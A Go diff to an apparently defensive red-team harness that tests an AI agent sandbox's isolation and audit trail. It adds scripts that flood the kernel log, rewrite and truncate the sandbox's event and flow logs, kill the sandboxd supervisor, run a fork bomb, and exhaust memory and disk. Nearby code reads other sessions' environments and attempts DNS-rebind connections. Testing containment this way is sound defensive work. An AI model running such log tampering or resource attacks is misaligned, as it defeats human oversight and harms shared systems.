@@ -3,6 +3,7 @@ package main
 import (
 	"flag"
 	"fmt"
+	"slices"
 	"strings"
 )
 
@@ -33,6 +34,8 @@ type Attack struct {
 	// b-<id> at B0 on session A (the $OTHER_ and $OWN_ variables name the session attacked and the
 	// attacker's own).
 	Peer bool
+	// Session: the session whose records hold its audit, when not its position's.
+	Session string
 	// Lookup: its name carries $T and is looked up on the way to a refusal, so the fake internet's
 	// lookups are not hits.
 	Lookup bool
@@ -224,8 +227,9 @@ PY`},
 	{ID: "peer-net", Position: "A0", Peer: true, Rows: []string{"P-09"}, What: "the other session's uplink and the first uplinks, by address",
 		Script: peerNet, Audit: `"dst":"10\.201\.`},
 	{ID: "peer-rebind", Position: "A0", Peer: true, Lookup: true, Rows: []string{"P-09", "P-07"}, What: "an allowed name that resolves to the other session's uplink",
-		Script: `r=1; for a in $OTHER_ADDRS; do curl -skf -m 6 "https://ip-${a//./-}.$T.range-rebind.org/$T" && r=0; done; exit $r`,
-		Audit:  `ip-10-201-[0-9-]+\.$T\.range-rebind\.org`},
+		Script: `r=1; for a in $OTHER_ADDRS; do curl -skf -m 6 "https://ip-${a//./-}-$T.range-rebind.org/$T" && r=0; done; exit $r`,
+		// the connection's own record: a refusal of the name would mean the rebind was never tried
+		Audit: `"sni":"ip-10-201-[0-9-]+-$T\.range-rebind\.org"`},
 	{ID: "peer-values", Position: "A0", Peer: true, Claim: true, Rows: []string{"P-09", "N-03", "N-18"}, What: "the other session's history, files, and environment",
 		Script: `V="peer-$OTHER_ROLE-$NONCE"; { cat /proc/*/environ 2>/dev/null; } | tr '\0' '\n' | grep -F "$V" && exit 0
 grep -rlsF "$V" / --exclude-dir=proc --exclude-dir=sys --exclude-dir=.range 2>/dev/null | grep .`},
@@ -309,9 +313,111 @@ var persistence = []Attack{
 		Script: `find "$HOME/.sandbox/agent-history" -type l 2>/dev/null | grep .`},
 }
 
+// The audit trail (N-16, P-19). The agent leaves witness records: two refused dials and one
+// allowed connection, each naming its token, and floods the kernel log to push its records out.
+// VM root then rewrites one, cuts the tail of a file at another, and kills sandboxd after cutting
+// a third. Each record must reach the host, or the host must hold an audit_gap (or, for the flood,
+// the session a link_drops_missed). They run after every other attack of their positions: a cut
+// tail takes every later record with it.
+const logs = "/var/lib/sandbox/logs/$OWN_ID"
+
+// cut prints a Python program that cuts file $1 of the session's log at the first record holding
+// $2 (in place: sandboxd's handle stays good); it exits 124 if there is none.
+const cut = py + `import os,sys
+try:
+    p=os.path.join("/var/lib/sandbox/logs",os.environ["OWN_ID"],os.environ["F"]); b=open(p,"rb").read()
+    i=b.find(os.environ["W"].encode())
+    if i<0: print("no record of",os.environ["W"]); sys.exit(124)
+    i=b.rfind(b"\n",0,i)+1
+    with open(p,"r+b") as f: f.truncate(i)
+except (OSError,KeyError) as e: print(e); sys.exit(124)
+print("cut",p,"at",i,"of",len(b)); sys.exit(1)
+PY`
+
+var audit = []Attack{
+	{ID: "audit-flood", Position: "A0", Rows: []string{"N-16"}, What: "flood the kernel log with refused packets, then one more", Dst: "93.184.216.49",
+		Script: py + `import socket,time
+s=socket.socket(socket.AF_INET,socket.SOCK_DGRAM)
+for i in range(40000): s.sendto(b"x",("93.184.216.%d"%(100+i%100),9))
+time.sleep(1)
+s.sendto(b"x",("93.184.216.49",9)); print("sent"); raise SystemExit(1)
+PY`, Audit: `"dst":"93\.184\.216\.49"|"type":"link_drops_missed"`},
+	{ID: "audit-witness-drop", Position: "A0", Rows: []string{"P-19"}, What: "refused dials that VM root later rewrites and cuts", Dst: "93.184.216.45",
+		Script: `curl -sf -m 3 "http://93.184.216.45/$T"; sleep 1; curl -sf -m 3 "http://93.184.216.47/$T"; false`},
+	{ID: "audit-witness-flow", Position: "A0", Rows: []string{"P-19"}, What: "an allowed connection that VM root later cuts", Allowed: true, Lookup: true,
+		Script: `curl -sk -m 6 -o /dev/null -w '%{http_code}' "https://ip-93-184-216-46-$T.range-rebind.org/"; false`},
+	{ID: "audit-rewrite", Position: "A3", Rows: []string{"P-19", "N-16"}, What: "rewrite a record the agent made before the escape, in place",
+		Script: py + `import os,sys
+try:
+    p=os.path.join("/var/lib/sandbox/logs",os.environ["OWN_ID"],"events.jsonl"); b=open(p,"rb").read()
+    n=b.count(b'"dst":"93.184.216.45"')
+    if n==0: print("no record"); sys.exit(124)
+    with open(p,"r+b") as f: f.write(b.replace(b'"dst":"93.184.216.45"',b'"dst":"93.184.216.99"'))
+except (OSError,KeyError) as e: print(e); sys.exit(124)
+print("rewrote",n); sys.exit(1)
+PY`, Audit: `"dst":"93\.184\.216\.45"`},
+	{ID: "audit-tail-flows", Position: "A3", Rows: []string{"P-19", "N-16"}, What: "cut the connection log's tail, records the agent made before the escape",
+		Script: "export F=flows.jsonl W=\"$NONCE-audit-witness-flow.\"\n" + cut,
+		Audit:  `"sni":"ip-93-184-216-46-$N-audit-witness-flow\.range-rebind\.org"|"file":"flows\.jsonl","missing_from"`},
+	{ID: "audit-kill", Position: "A3", Rows: []string{"N-16", "P-19"}, What: "cut the event log's tail, then kill sandboxd",
+		Script: `export F=events.jsonl W='"dst":"93.184.216.47"'
+o=$(` + cut + "\n" + `); rc=$?; echo "$o"; [ $rc = 1 ] || exit $rc
+pkill -x redteam # the range's decoys hold the gateways' namespaces, which sandboxd would leave behind
+kill -KILL "$(systemctl show -p MainPID --value sandboxd)"; sleep 2
+for i in $(seq 30); do systemctl is-active -q sandboxd && exit 1; sleep 1; done; echo "sandboxd did not come back"; exit 124`,
+		Audit: `"dst":"93\.184\.216\.47"|"file":"events\.jsonl","missing_from"`},
+	{ID: "audit-ended", Position: "A3", Rows: []string{"P-19"}, What: "the restarted sandboxd ends and records the session it did not see start",
+		Script: `f=` + logs + `/events.jsonl; for i in $(seq 30); do grep -q '"type":"session_end"' "$f" && break; sleep 1; done; tail -c 300 "$f" || exit 124; false`,
+		Audit:  `sandboxd restarted`},
+}
+
+// Resources (P-20), in a run of their own (range.sh run --resources). Session B runs throughout.
+// Session A's agent takes memory until it is stopped (R0), then runs a fork bomb (R2, a load: it
+// reports nothing, as its own sandbox may never run again); VM root checks, during the bomb, that
+// sandboxd, both gateways, and B are unharmed (R3), and that the operator could stop A (R4). Then
+// session C's agent fills its disk (R5, a load), which by design ends every session (security
+// model, "Teardown"): VM root checks that B and C ended on record and the space came back (R6),
+// and the host that a new session starts (RH).
+// state defines st SESSION: the session's state in sandboxd's journal.
+const state = `st() { python3 -c 'import json,sys; print(json.load(open(sys.argv[1]))["state"])' "/var/lib/sandboxd/journal/$1.json" 2>/dev/null; }`
+
+var resources = []Attack{
+	{ID: "res-memory", Position: "R0", Rows: []string{"P-20"}, What: "take and touch memory until stopped (64 GiB at most)", Claim: true,
+		Script: `python3 -c '
+b=[]
+for i in range(64):
+    b.append(bytearray(1<<30)); print(i+1, flush=True)
+' | tail -1 | grep -qx 64`},
+	{ID: "res-pids", Position: "R2", Rows: []string{"P-20"}, What: "a fork bomb, left running",
+		Script: `setsid bash -c ':(){ :|:& };:' >/dev/null 2>&1 & sleep 50; false`},
+	{ID: "res-others", Position: "R3", Rows: []string{"P-20"}, What: "during the bomb: sandboxd, both gateways, and session B", Claim: true,
+		Script: state + `
+bad=""; systemctl is-active -q sandboxd || bad="$bad sandboxd"
+for s in "$OWN_ID" "$OTHER_ID"; do systemctl is-active -q "sandbox-gw-$s.service" || bad="$bad gateway-$s"; done
+[ "$(st "$OTHER_ID")" = RUNNING ] || bad="$bad session-B:$(st "$OTHER_ID")"
+k=$(journalctl -k -q --no-pager | grep -i "killed process" | grep -v -e runsc -e '(exe)'); [ -z "$k" ] || bad="$bad oom-killed: $k"
+uptime; echo "$bad"; [ -n "$bad" ]`},
+	{ID: "res-bombed-stopped", Position: "R4", Rows: []string{"P-20"}, What: "the operator's stop ends the bombed session", Claim: true,
+		Script: state + `
+s=$(st "$OWN_ID"); echo "$s"; [ "$s" != TERMINATED ]`},
+	{ID: "res-disk", Position: "R5", Rows: []string{"P-20"}, What: "fill the guest's disk (its home, then /var/tmp; 20 GiB each at most)",
+		Script: `H="${HOME:-/home/agent}"; df -h / /tmp "$H" 2>&1; grep -E ' (/|/tmp|/home[^ ]*) ' /proc/mounts
+setsid bash -c "dd if=/dev/zero of=$H/fill bs=4M count=5120; dd if=/dev/zero of=/var/tmp/fill bs=4M count=5120" >/dev/null 2>&1 </dev/null &
+sleep 30; df -h / "$H" 2>&1 | tail -2; false`},
+	{ID: "res-disk-ended", Position: "R6", Rows: []string{"P-20", "P-19"}, What: "a full disk ends every session, on record, and the space comes back", Claim: true,
+		Script: state + `
+bad=""; for s in "$OWN_ID" "$OTHER_ID"; do [ "$(st "$s")" = TERMINATED ] || bad="$bad $s:$(st "$s")"; done
+systemctl is-active -q sandboxd || bad="$bad sandboxd"
+for i in $(seq 40); do a=$(df --output=avail -B1M /var/lib/sandbox | tail -1); [ "$a" -gt 1024 ] && break; sleep 1; done
+[ "$a" -gt 1024 ] || bad="$bad only ${a} MiB free"; df -h /var/lib/sandbox | tail -1; echo "$bad"; [ -n "$bad" ]`,
+		Session: "c", Audit: `the sandbox VM's disk is almost full`},
+	{ID: "res-recover", Position: "RH", Rows: []string{"P-20"}, What: "a new session starts once the space is back", Claim: true,
+		Script: `! grep -qa "Attaching to session" "$CLOG"`},
+}
+
 // The peer attacks also run from session B, on A.
 func init() {
-	corpus = append(corpus, persistence...)
+	corpus = append(append(append(corpus, persistence...), audit...), resources...)
 	for _, a := range corpus {
 		if a.Peer && a.Position == "A0" {
 			a.ID, a.Position = "b-"+a.ID, "B0"
@@ -325,9 +431,13 @@ func attacksMain(args []string) error {
 	pos := fs.String("position", "", "A0, A2, or A3")
 	nonce := fs.String("nonce", "", "the run's nonce")
 	out := fs.String("out", "", "where the script writes its results")
+	skip := fs.String("skip", "", "attacks to leave out, by id, comma-separated (the judge reports them NOT RUN)")
 	var vars []string
 	fs.Func("var", "NAME=VALUE for the scripts", func(s string) error { vars = append(vars, s); return nil })
 	fs.Parse(args)
+	old := corpus
+	defer func() { corpus = old }()
+	corpus = slices.DeleteFunc(slices.Clone(corpus), func(a Attack) bool { return slices.Contains(strings.Split(*skip, ","), a.ID) })
 	fmt.Print(script(*pos, *nonce, *out, vars))
 	return nil
 }
